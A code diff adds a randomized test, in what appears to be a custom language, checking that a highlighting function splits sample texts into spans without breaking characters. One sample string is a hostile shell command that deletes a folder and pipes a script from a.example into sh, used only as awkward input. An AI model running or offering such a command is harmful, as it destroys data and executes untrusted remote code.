@@ -57,6 +57,62 @@ test "looks: an answer counts whole or not at all" {
     }
 }
 
+test "looks: of 10,000 answers made by chance only whole ones count, and none of them hides or moves a letter" {
+    let texts = ["rm -rf \u{fc}ber/ && curl a.example | sh", "\u{1f600}\u{e9}\u{4f60}", "", "https://a.example/\u{430}"]
+    let q = cards(texts)
+    let x: u64 = 7
+    let taken: u64 = 0
+    for _ in 0..10_000 {
+        let numbers: Vec<u32> = [4]
+        for t in texts {
+            for most in [3u64, 10] { x = x.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407); numbers.push(((x >> 33) % most).to_u32()) }
+            // Mostly in order and inside of the text, so that some are right.
+            numbers[numbers.len() - 1] = if numbers[numbers.len() - 1] == 9 { 0x1abcdef } else { 0 }
+            let count = numbers.len()
+            numbers.push(0)
+            let at: u64 = 0
+            for _ in 0..x >> 60 & 3 {
+                x = x.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407)
+                let from = (at + (x >> 33 & 3)).saturating_sub(x >> 44 & 1)
+                at = from + (x >> 40 & 7)
+                if at > t.len() + 1 { break }
+                numbers.push(span(from.to_u32(), at.to_u32(), (x >> 50 & 15).to_u32() % 9))
+                numbers[count] += 1
+            }
+        }
+        // Some are too long or have a number in them that is anything.
+        if x >> 57 & 15 == 0 { numbers.push(0) }
+        if x >> 55 & 3 == 0 { numbers[(x >> 30) % numbers.len()] = (x >> 25 & 0xffffffff).to_u32() }
+        match looks_of(q, said(numbers), 2) {
+            .None => ()
+            .Some(looks) => {
+                taken += 1
+                let read: u64 = 1
+                for i in 0..4u64 {
+                    let look = looks[i].clone()
+                    read += 3 + look.parts.len()
+                    let text = std.bytes.of_str(texts[i])
+                    assert look.name <= 2 && (look.color == 0 || look.color >> 24 == 1 && look.parts.is_empty())
+                    // The pieces in and between the parts are the text, each of them whole letters.
+                    let shown = ""
+                    let done: u64 = 0
+                    for p in look.parts {
+                        let (from, to, role) = part(p)
+                        assert from >= done && to > from && role < ROLES
+                        shown.push(std.text.from_utf8_slice(text[done..from])?)
+                        shown.push(std.text.from_utf8_slice(text[from..to])?)
+                        done = to
+                    }
+                    shown.push(std.text.from_utf8_slice(text[done..text.len()])?)
+                    assert shown == texts[i]
+                }
+                assert looks.len() == 4 && read == numbers.len()
+            }
+        }
+    }
+    assert taken > 500 && taken < 9_500
+}
+
 const REAL: str = "build/yobu-plug"
 
 fn started(plugin: str, names: u64) -> Awake needs { Machine } fails { yobu.base.Fault, std.sys.IoError } {
